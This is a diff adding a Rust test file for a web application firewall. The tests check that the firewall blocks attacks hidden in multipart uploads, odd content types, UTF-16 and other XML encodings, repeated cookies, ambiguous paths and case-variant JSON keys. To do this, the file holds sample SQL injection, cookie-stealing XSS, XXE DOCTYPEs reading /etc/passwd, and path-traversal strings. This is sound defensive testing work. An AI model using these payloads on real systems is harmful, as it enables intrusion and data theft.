@@ -1,0 +1,751 @@
+//! Request inputs read by the CRS v4.31.0 rule set at paranoia level 1 with the default policy:
+//! multipart file name parameters, body content types, XML encodings and `DOCTYPE`s, repeated
+//! typed cookies, static rules on paths with `;` parameters or backslashes, and JSON keys equal
+//! under case folding.
+
+use std::sync::Arc;
+use std::time::Instant;
+
+use fastwaf_core::{
+    Action, AdapterKind, BodyChunk, Digest, GatewayKind, HeaderList, MediaRange, Mode, Phases,
+    PluginRegistry, Reason, RequestHead, RequestId, Step, TxMeta, Verdict,
+};
+use fastwaf_engine::{CompileLimits, CompiledPolicy, ObjectStore, Transaction, compile_policy};
+use fastwaf_ir::{
+    Additional, ApiModel, ApiSpec, CaseVariantKeys, FastwafExt, Format, Method, NumberC, ObjectC,
+    Operation, Param, ParamIn, PathMatchIr, PathMatchType, PolicyIr, RequestBodyIr, Schema,
+    SchemaId, SchemaNode, ServerBinding, SpecVersion, StaticAction, StaticMatchIr, StaticRuleIr,
+    StringC, Style, TypeSet,
+};
+use fastwaf_rules::crs::load_crs_v4_31_0;
+
+const SQLI: &str = "1' UNION SELECT password FROM users--";
+const XSS: &str = "<script>alert(document.cookie)</script>";
+
+fn node(s: Schema) -> SchemaNode {
+    SchemaNode::Schema(Box::new(s))
+}
+
+fn spec() -> ApiSpec {
+    let schemas = vec![
+        node(Schema {
+            types: TypeSet::INTEGER,
+            number: Some(NumberC::default()),
+            ..Schema::default()
+        }),
+        node(Schema {
+            types: TypeSet::OBJECT,
+            object: Some(ObjectC {
+                properties: [("role".to_owned(), SchemaId(2))].into(),
+                additional: Additional::Allow,
+                ..ObjectC::default()
+            }),
+            ..Schema::default()
+        }),
+        node(Schema {
+            types: TypeSet::STRING,
+            enum_values: Some(vec![fastwaf_ir::JsonLiteral::String("user".into())]),
+            ..Schema::default()
+        }),
+        node(Schema {
+            types: TypeSet::STRING,
+            string: Some(StringC::default()),
+            ..Schema::default()
+        }),
+        node(Schema {
+            types: TypeSet::STRING,
+            string: Some(StringC {
+                format: Some(Format::Binary),
+                ..StringC::default()
+            }),
+            ..Schema::default()
+        }),
+    ];
+    let param = |name: &str, location: ParamIn, schema: u32| Param {
+        name: name.into(),
+        location,
+        required: false,
+        style: Style::Form,
+        explode: location == ParamIn::Query,
+        schema: SchemaId(schema),
+        allow_empty: false,
+        allow_reserved: false,
+    };
+    let op = |id: &str, method: Method, template: &str| Operation {
+        id: id.into(),
+        method,
+        template: template.into(),
+        params: Vec::new(),
+        body: None,
+        security: Vec::new(),
+        ext: FastwafExt::default(),
+    };
+    let mut items = op("listItems", Method::Get, "/items");
+    items.params = vec![
+        param("sid", ParamIn::Cookie, 0),
+        param("q", ParamIn::Query, 3),
+    ];
+    let mut users = op("createUser", Method::Post, "/users");
+    users.body = Some(RequestBodyIr {
+        required: true,
+        content: vec![(MediaRange::parse("application/json").unwrap(), SchemaId(1))],
+    });
+    let mut upload = op("upload", Method::Post, "/blobs");
+    upload.body = Some(RequestBodyIr {
+        required: true,
+        content: vec![(
+            MediaRange::parse("application/octet-stream").unwrap(),
+            SchemaId(4),
+        )],
+    });
+    ApiSpec {
+        name: "shop".into(),
+        source_digest: Digest::sha256(b"shop"),
+        version: SpecVersion::Oas31,
+        servers: vec![ServerBinding {
+            hosts: vec![],
+            base_path: "/api".into(),
+            match_hosts: false,
+        }],
+        operations: vec![items, users, upload],
+        schemas,
+        patterns: vec![],
+        security_schemes: vec![],
+    }
+}
+
+fn crs_policy(with_api: bool, f: impl FnOnce(&mut PolicyIr)) -> Arc<CompiledPolicy> {
+    let set = load_crs_v4_31_0().expect("crs loads").rule_set;
+    let mut store = ObjectStore::new();
+    let rules = store.add_rule_set(set).unwrap();
+    let mut ir = PolicyIr::with_defaults(rules);
+    if with_api {
+        let api = store
+            .add_api_model(ApiModel {
+                specs: vec![spec()],
+            })
+            .unwrap();
+        ir.api = Some(api);
+    }
+    ir.signatures.detection_pl = 1;
+    ir.signatures.blocking_pl = 1;
+    if cfg!(debug_assertions) {
+        ir.timeouts.request_cpu_budget_ms = 60_000;
+    }
+    f(&mut ir);
+    Arc::new(
+        compile_policy(
+            &ir,
+            &store,
+            &PluginRegistry::new(),
+            &CompileLimits::default(),
+        )
+        .unwrap_or_else(|d| panic!("policy compiles: {d:?}")),
+    )
+}
+
+fn strict(ir: &mut PolicyIr) {
+    ir.mode = Mode::Strict;
+}
+
+struct R {
+    method: &'static str,
+    path: String,
+    headers: Vec<(String, Vec<u8>)>,
+    body: Option<Vec<u8>>,
+}
+
+fn get(path: &str) -> R {
+    R {
+        method: "GET",
+        path: path.to_owned(),
+        headers: vec![],
+        body: None,
+    }
+}
+
+fn post(path: &str, ct: &str, body: impl AsRef<[u8]>) -> R {
+    let b = body.as_ref().to_vec();
+    R {
+        method: "POST",
+        path: path.to_owned(),
+        headers: vec![
+            ("content-type".into(), ct.as_bytes().to_vec()),
+            ("content-length".into(), b.len().to_string().into_bytes()),
+        ],
+        body: Some(b),
+    }
+}
+
+impl R {
+    fn h(mut self, n: &str, v: impl AsRef<[u8]>) -> Self {
+        self.headers.push((n.to_owned(), v.as_ref().to_vec()));
+        self
+    }
+}
+
+fn run(p: &Arc<CompiledPolicy>, r: R) -> (Verdict, Transaction) {
+    let mut headers = HeaderList::new();
+    for (n, v) in &r.headers {
+        headers.push(n.clone(), v.clone());
+    }
+    let head = RequestHead {
+        method: r.method.as_bytes(),
+        path_and_query: r.path.as_bytes(),
+        authority: b"shop.example.com",
+        scheme: b"https",
+        headers: &headers,
+        client_ip: Some("203.0.113.9".parse().unwrap()),
+        gateway_request_id: None,
+        trace_parent: None,
+        end_of_stream: r.body.as_ref().is_none_or(Vec::is_empty),
+    };
+    let mut tx = Transaction::new(
+        p.clone(),
+        TxMeta {
+            request_id: RequestId::parse(b"body-inputs").unwrap(),
+            adapter: AdapterKind::ExtProc,
+            gateway: GatewayKind::EnvoyGateway,
+            started: Instant::now(),
+        },
+    );
+    let mut step = tx.on_request_headers(&head);
+    if matches!(step, Step::NeedBody) {
+        step = tx.on_request_body(BodyChunk {
+            data: r.body.as_deref().unwrap_or(&[]),
+            end_of_stream: true,
+            last_delivery: true,
+        });
+    }
+    let Step::Done(v) = step else {
+        panic!("no verdict")
+    };
+    (v, tx)
+}
+
+fn has(tx: &Transaction, code: &str) -> Option<u32> {
+    tx.findings()
+        .iter()
+        .find(|f| f.rule.as_deref() == Some(code))
+        .map(|f| f.score)
+}
+
+fn signature_hit(tx: &Transaction) -> bool {
+    tx.findings().iter().any(|f| {
+        f.rule
+            .as_deref()
+            .is_some_and(|r| r.starts_with("941") || r.starts_with("942"))
+    })
+}
+
+fn form(v: &str) -> String {
+    format!(
+        "id={}",
+        v.replace('%', "%25").replace(' ', "+").replace('\'', "%27")
+    )
+}
+
+fn part(disposition: &str, content: &str) -> String {
+    format!(
+        "--XyZ\r\nContent-Disposition: form-data; name=\"id\"{disposition}\r\n\r\n{content}\r\n--XyZ--\r\n"
+    )
+}
+
+#[test]
+fn multipart_part_whose_file_name_is_not_definite_is_inspected_as_a_field() {
+    let p = crs_policy(false, |_| {});
+    for disposition in [
+        "; filename*=UTF-8''a.txt",
+        "; filename=\"\"",
+        "; filename=\"\"; filename*=UTF-8''a.txt",
+        "; filename=\"a.txt\"; filename*=UTF-8''",
+        "; filename=\"a.txt\"; filename*=a.txt",
+    ] {
+        let body = part(disposition, &format!("{SQLI} {XSS}"));
+        let (v, tx) = run(
+            &p,
+            post("/comments", "multipart/form-data; boundary=XyZ", body),
+        );
+        assert_eq!(v.action, Action::Block, "{disposition}");
+        assert!(signature_hit(&tx), "{disposition}");
+        assert!(tx.multipart_filenames().iter().all(|(n, _)| n == "id"));
+    }
+}
+
+#[test]
+fn multipart_part_with_a_definite_file_name_keeps_its_content_uninspected() {
+    let p = crs_policy(false, |_| {});
+    for disposition in [
+        "; filename=\"a.txt\"",
+        "; filename=\"a.txt\"; filename*=UTF-8''b.txt",
+    ] {
+        let body = part(disposition, &format!("{SQLI} {XSS}"));
+        let (v, tx) = run(
+            &p,
+            post("/comments", "multipart/form-data; boundary=XyZ", body),
+        );
+        assert_eq!(v.action, Action::Allow, "{disposition}");
+        assert!(!signature_hit(&tx));
+    }
+}
+
+#[test]
+fn field_like_binary_part_is_inspected_up_to_its_first_binary_byte() {
+    let p = crs_policy(false, |_| {});
+    let body = part("; filename*=UTF-8''a.txt", &format!("{SQLI}\0\x01"));
+    let (v, tx) = run(
+        &p,
+        post("/comments", "multipart/form-data; boundary=XyZ", body),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    let body = part(
+        "; filename*=UTF-8''a.png",
+        &format!("\0PNG\r\n\x1a\n{SQLI}"),
+    );
+    let (v, tx) = run(
+        &p,
+        post("/comments", "multipart/form-data; boundary=XyZ", body),
+    );
+    assert_eq!(v.action, Action::Allow);
+    assert!(!signature_hit(&tx));
+}
+
+#[test]
+fn invalid_content_type_is_read_leniently_and_flagged() {
+    let p = crs_policy(false, |_| {});
+    for ct in [
+        "application/x-www-form-urlencoded; charset",
+        "application/x-www-form-urlencoded;charset=utf-8;x",
+        "application/x-www-form-urlencoded, text/html",
+    ] {
+        for payload in [SQLI, XSS] {
+            let (v, tx) = run(&p, post("/comments", ct, form(payload)));
+            assert_eq!(v.action, Action::Block, "{ct}");
+            assert!(signature_hit(&tx), "{ct}");
+            assert_eq!(has(&tx, "body.contentTypeInvalid"), Some(5), "{ct}");
+        }
+    }
+    let mut body = form(SQLI).into_bytes();
+    body.extend_from_slice(b"&pad=\xff");
+    let (v, tx) = run(
+        &p,
+        post(
+            "/comments",
+            "application/x-www-form-urlencoded; charset",
+            body,
+        ),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    assert!(has(&tx, "form.invalidUtf8").is_some());
+
+    let (v, tx) = run(
+        &p,
+        post(
+            "/comments",
+            "application/x-www-form-urlencoded; charset",
+            "a=b",
+        ),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(v.reason, Reason::ParseError);
+    assert!(!signature_hit(&tx));
+
+    let p = crs_policy(false, strict);
+    let (v, tx) = run(
+        &p,
+        post(
+            "/comments",
+            "application/x-www-form-urlencoded; charset",
+            "a=b",
+        ),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(v.reason, Reason::ParseError);
+    assert_eq!(tx.detail(), Some("body.contentTypeInvalid"));
+}
+
+#[test]
+fn multipart_with_repeated_boundary_parameter_is_parsed() {
+    let p = crs_policy(false, |_| {});
+    let body = part("", SQLI);
+    let (v, _) = run(
+        &p,
+        post("/comments", "multipart/form-data; boundary=XyZ", &body),
+    );
+    assert_eq!(v.action, Action::Block);
+    let (v, tx) = run(
+        &p,
+        post(
+            "/comments",
+            "multipart/form-data; boundary=XyZ; boundary=XyZ",
+            &body,
+        ),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    assert!(has(&tx, "body.contentTypeInvalid").is_some());
+}
+
+#[test]
+fn body_without_a_structured_parser_is_scanned_as_text() {
+    let p = crs_policy(false, |_| {});
+    let body = format!("{{\"id\":\"{SQLI}\",\"c\":\"{XSS}\"}}");
+    for ct in [
+        "application/octet-stream",
+        "text/plain",
+        "application/x-json-stream",
+        "application/vnd.example",
+    ] {
+        let (v, tx) = run(&p, post("/comments", ct, &body));
+        assert_eq!(v.action, Action::Block, "{ct}");
+        assert!(signature_hit(&tx), "{ct}");
+    }
+    let mut trailing = body.clone().into_bytes();
+    trailing.extend_from_slice(b"\0\0\x01");
+    let (v, tx) = run(&p, post("/comments", "application/octet-stream", trailing));
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    let mut none = R {
+        method: "POST",
+        path: "/comments".into(),
+        headers: vec![],
+        body: Some(body.clone().into_bytes()),
+    };
+    none = none.h("content-length", body.len().to_string());
+    let (v, tx) = run(&p, none);
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+}
+
+#[test]
+fn binary_body_is_not_scanned_past_its_leading_text() {
+    let p = crs_policy(false, |ir| {
+        ir.body.allowed_content_types = vec!["application/octet-stream".into()];
+    });
+    let mut png = b"\x89PNG\r\n\x1a\n\0\0\0\rIHDR".to_vec();
+    png.extend_from_slice(format!("{SQLI} {XSS}").as_bytes());
+    let (v, tx) = run(&p, post("/upload", "application/octet-stream", png));
+    assert_eq!(v.action, Action::Allow);
+    assert!(tx.findings().is_empty());
+}
+
+#[test]
+fn body_content_type_outside_the_allowed_list_is_scored() {
+    let p = crs_policy(false, |_| {});
+    let (v, tx) = run(&p, post("/notes", "text/plain", "hello"));
+    assert_eq!(v.action, Action::Log);
+    assert_eq!(v.reason, Reason::ContentTypeMismatch);
+    assert_eq!(has(&tx, "body.contentTypeNotAllowed"), Some(3));
+    for ct in [
+        "application/json",
+        "application/problem+json",
+        "application/soap+xml",
+        "multipart/form-data; boundary=XyZ",
+        "application/grpc",
+    ] {
+        let (_, tx) = run(&p, post("/notes", ct, "x"));
+        assert_eq!(has(&tx, "body.contentTypeNotAllowed"), None, "{ct}");
+    }
+    let (_, tx) = run(&p, get("/notes").h("content-type", "text/plain"));
+    assert_eq!(has(&tx, "body.contentTypeNotAllowed"), None);
+
+    let p = crs_policy(false, |ir| {
+        ir.body.allowed_content_types = vec!["text/*".into()];
+    });
+    let (v, tx) = run(&p, post("/notes", "text/plain", "hello"));
+    assert_eq!(v.action, Action::Allow);
+    assert!(tx.findings().is_empty());
+
+    let p = crs_policy(false, strict);
+    let (v, tx) = run(&p, post("/notes", "text/plain", "hello"));
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(v.reason, Reason::ContentTypeMismatch);
+    assert_eq!(tx.detail(), Some("body.contentTypeNotAllowed"));
+}
+
+#[test]
+fn declared_binary_body_follows_the_operation() {
+    let p = crs_policy(true, |_| {});
+    let body = format!("{SQLI} {XSS}");
+    let (v, tx) = run(&p, post("/api/blobs", "application/octet-stream", &body));
+    assert_eq!(v.action, Action::Allow);
+    assert!(tx.findings().is_empty());
+    let (v, tx) = run(
+        &p,
+        post(
+            "/api/users",
+            "text/plain",
+            format!("{{\"role\":\"{SQLI}\"}}"),
+        ),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(has(&tx, "body.contentTypeNotAllowed"), None);
+    assert!(signature_hit(&tx));
+}
+
+fn utf16le_bom(s: &str) -> Vec<u8> {
+    let mut out = vec![0xFF, 0xFE];
+    for u in s.encode_utf16() {
+        out.extend_from_slice(&u.to_le_bytes());
+    }
+    out
+}
+
+fn utf16be(s: &str) -> Vec<u8> {
+    s.encode_utf16().flat_map(u16::to_be_bytes).collect()
+}
+
+#[test]
+fn xml_in_utf16_is_decoded_and_inspected() {
+    let p = crs_policy(false, |_| {});
+    let doc = format!(
+        "<?xml version=\"1.0\" encoding=\"UTF-16\"?><r><id>{SQLI}</id><c>{}</c></r>",
+        XSS.replace('<', "&lt;")
+    );
+    for (ct, body) in [
+        ("application/xml", utf16le_bom(&doc)),
+        ("text/xml; charset=utf-16", utf16le_bom(&doc)),
+        ("text/xml; charset=utf-16be", utf16be(&doc)),
+        ("application/xml", utf16be(&doc)),
+    ] {
+        let (v, tx) = run(&p, post("/soap", ct, body));
+        assert_eq!(v.action, Action::Block, "{ct}");
+        assert!(signature_hit(&tx), "{ct}");
+        assert!(
+            tx.findings()
+                .iter()
+                .all(|f| f.rule.as_deref() != Some("xml.charset"))
+        );
+    }
+}
+
+#[test]
+fn xml_in_other_encodings_is_still_inspected() {
+    let p = crs_policy(false, |_| {});
+    let doc = format!("<?xml version=\"1.0\"?><r><id>{SQLI}</id><n>caf\u{e9}</n></r>");
+    let latin: Vec<u8> = doc.chars().map(|c| c as u8).collect();
+    let (v, tx) = run(&p, post("/soap", "text/xml; charset=iso-8859-1", &latin));
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    assert_eq!(has(&tx, "xml.charset"), None);
+    let (v, tx) = run(&p, post("/soap", "text/xml; charset=windows-1251", &latin));
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    assert_eq!(has(&tx, "xml.charset"), Some(3));
+    let ill = format!("<r><id>{SQLI}</id></r>&bogus;");
+    let (v, tx) = run(&p, post("/soap", "application/xml", ill));
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    let (v, tx) = run(
+        &p,
+        post("/soap", "text/xml; charset=utf-7", "<r>+ADw-x+AD4-</r>"),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(v.reason, Reason::ParseError);
+    assert_eq!(tx.detail(), Some("xml.charset"));
+    let p = crs_policy(false, strict);
+    let (v, tx) = run(
+        &p,
+        post("/soap", "text/xml; charset=windows-1251", "<r>ok</r>"),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(tx.detail(), Some("xml.charset"));
+}
+
+#[test]
+fn xml_doctype_with_external_identifier_or_subset_is_refused() {
+    for f in [
+        (|_: &mut PolicyIr| {}) as fn(&mut PolicyIr),
+        |ir: &mut PolicyIr| ir.mode = Mode::Monitor,
+        strict,
+    ] {
+        let p = crs_policy(false, f);
+        for doc in [
+            "<?xml version=\"1.0\"?><!DOCTYPE r SYSTEM \"http://198.51.100.7/x.dtd\"><r>ok</r>",
+            "<?xml version=\"1.0\"?><!DOCTYPE r PUBLIC \"-//x//y\" \"http://198.51.100.7/x.dtd\"><r>ok</r>",
+            "<?xml version=\"1.0\"?><!DOCTYPE r SYSTEM \"http://198.51.100.7/x.dtd\"><r>&exfil;</r>",
+            "<?xml version=\"1.0\"?><!DOCTYPE r [<!ELEMENT r ANY>]><r>ok</r>",
+        ] {
+            let (v, tx) = run(&p, post("/soap", "application/xml", doc));
+            assert_eq!(v.reason, Reason::ParseError, "{doc}");
+            assert_ne!(v.action, Action::Allow, "{doc}");
+            assert_eq!(tx.detail(), Some("xml.doctype"), "{doc}");
+        }
+        let (v, tx) = run(
+            &p,
+            post(
+                "/soap",
+                "application/xml",
+                "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
+            ),
+        );
+        assert_ne!(v.action, Action::Allow);
+        assert_eq!(tx.detail(), Some("xml.entityDeclaration"));
+        let (v, _) = run(
+            &p,
+            post("/soap", "application/xml", "<!DOCTYPE r><r>ok</r>"),
+        );
+        assert_eq!(v.action, Action::Allow);
+    }
+}
+
+#[test]
+fn repeated_typed_cookie_is_validated_and_scanned() {
+    let p = crs_policy(true, |_| {});
+    let (v, _) = run(&p, get("/api/items").h("cookie", "sid=5"));
+    assert_eq!(v.action, Action::Allow);
+    let (v, tx) = run(
+        &p,
+        get("/api/items").h("cookie", format!("sid=5; sid={SQLI}")),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    let (v, tx) = run(
+        &p,
+        get("/api/items")
+            .h("cookie", "sid=5")
+            .h("cookie", format!("sid={XSS}")),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert!(signature_hit(&tx));
+    let (v, tx) = run(&p, get("/api/items").h("cookie", "sid=5; sid=6"));
+    assert_eq!(v.action, Action::Block);
+    assert!(
+        tx.findings()
+            .iter()
+            .any(|f| f.keyword.as_deref() == Some("duplicateParameter"))
+    );
+}
+
+fn static_rule(name: &str, action: StaticAction, prefix: &str) -> StaticRuleIr {
+    StaticRuleIr {
+        name: name.into(),
+        action,
+        comment: "test".into(),
+        r#match: StaticMatchIr {
+            paths: vec![PathMatchIr {
+                r#type: PathMatchType::PathPrefix,
+                value: prefix.into(),
+            }],
+            ..StaticMatchIr::default()
+        },
+    }
+}
+
+#[test]
+fn static_allow_does_not_apply_to_ambiguous_paths() {
+    let p = crs_policy(false, |ir| {
+        ir.static_rules = vec![static_rule("health", StaticAction::Allow, "/health")];
+    });
+    let q = SQLI.replace(' ', "%20").replace('\'', "%27");
+    let (v, tx) = run(&p, get(&format!("/health/live?q={q}")));
+    assert_eq!(v.action, Action::Allow);
+    assert!(tx.inspection_skipped());
+    for path in [
+        format!("/health/../api/items?q={q}"),
+        format!("/health/..;/api/items?q={q}"),
+        format!("/health;/../api/items?q={q}"),
+        format!("/health/..%3B/api/items?q={q}"),
+        format!("/health/..;x=1/api/items?q={q}"),
+        format!("/health/..\\api\\items?q={q}"),
+        format!("/health;x/live?q={q}"),
+        format!("/health/live%2F..%2F..%2Fapi?q={q}"),
+    ] {
+        let (v, tx) = run(&p, get(&path));
+        assert!(!tx.inspection_skipped(), "{path}");
+        assert_eq!(v.action, Action::Block, "{path}");
+    }
+    let (_, tx) = run(&p, get("/health/..;/api/items"));
+    assert_eq!(has(&tx, "path.dotSegmentParameter"), Some(3));
+    let p = crs_policy(false, |ir| ir.normalization.strict = true);
+    let (v, tx) = run(&p, get("/x/..;/api/items"));
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(tx.detail(), Some("path.dotSegmentParameter"));
+}
+
+#[test]
+fn static_deny_also_matches_the_alternate_path() {
+    let p = crs_policy(false, |ir| {
+        ir.static_rules = vec![static_rule("admin", StaticAction::Deny, "/admin")];
+    });
+    for path in [
+        "/admin/x",
+        "/public/..;/admin",
+        "/public/..%3B/admin/users",
+        "/public\\..\\admin",
+        "/admin;jsessionid=1/x",
+    ] {
+        let (v, tx) = run(&p, get(path));
+        assert_eq!(v.reason, Reason::StaticDeny, "{path}");
+        assert_eq!(tx.static_rule(), Some("admin"), "{path}");
+    }
+    let (v, _) = run(&p, get("/public/admin"));
+    assert_eq!(v.action, Action::Allow);
+}
+
+#[test]
+fn json_keys_equal_under_case_folding() {
+    let p = crs_policy(true, |_| {});
+    let (v, _) = run(
+        &p,
+        post("/api/users", "application/json", r#"{"role":"admin"}"#),
+    );
+    assert_eq!(v.action, Action::Block);
+    for body in [
+        r#"{"role":"user","Role":"admin"}"#,
+        r#"{"role":"user","ROLE":"admin"}"#,
+        "{\"role\":\"user\",\"\u{212a}ey\":1,\"key\":2}",
+        r#"{"a":{"x":1,"X":2}}"#,
+    ] {
+        let (_, tx) = run(&p, post("/api/users", "application/json", body));
+        assert_eq!(has(&tx, "json.caseVariantKey"), Some(3), "{body}");
+    }
+    let (v, tx) = run(
+        &p,
+        post(
+            "/api/users",
+            "application/json",
+            r#"{"role":"user","a":{"role":1}}"#,
+        ),
+    );
+    assert_eq!(v.action, Action::Allow);
+    assert_eq!(has(&tx, "json.caseVariantKey"), None);
+
+    let p = crs_policy(true, strict);
+    let (v, tx) = run(
+        &p,
+        post(
+            "/api/users",
+            "application/json",
+            r#"{"role":"user","Role":"admin"}"#,
+        ),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(v.reason, Reason::ParseError);
+    assert_eq!(tx.detail(), Some("json.caseVariantKey"));
+
+    let p = crs_policy(true, |ir| {
+        ir.mode = Mode::Strict;
+        ir.limits.json.case_variant_keys = Some(CaseVariantKeys::Ignore);
+    });
+    let (v, tx) = run(
+        &p,
+        post(
+            "/api/users",
+            "application/json",
+            r#"{"role":"user","Role":"user"}"#,
+        ),
+    );
+    assert_eq!(v.action, Action::Allow);
+    assert_eq!(has(&tx, "json.caseVariantKey"), None);
+
+    let p = crs_policy(false, |ir| {
+        ir.limits.json.case_variant_keys = Some(CaseVariantKeys::Reject);
+    });
+    let body = "--XyZ\r\nContent-Disposition: form-data; name=\"meta\"\r\nContent-Type: application/json\r\n\r\n{\"a\":1,\"A\":2}\r\n--XyZ--\r\n";
+    let (v, tx) = run(&p, post("/x", "multipart/form-data; boundary=XyZ", body));
+    assert_eq!(v.action, Action::Block);
+    assert_eq!(tx.detail(), Some("json.caseVariantKey"));
+}
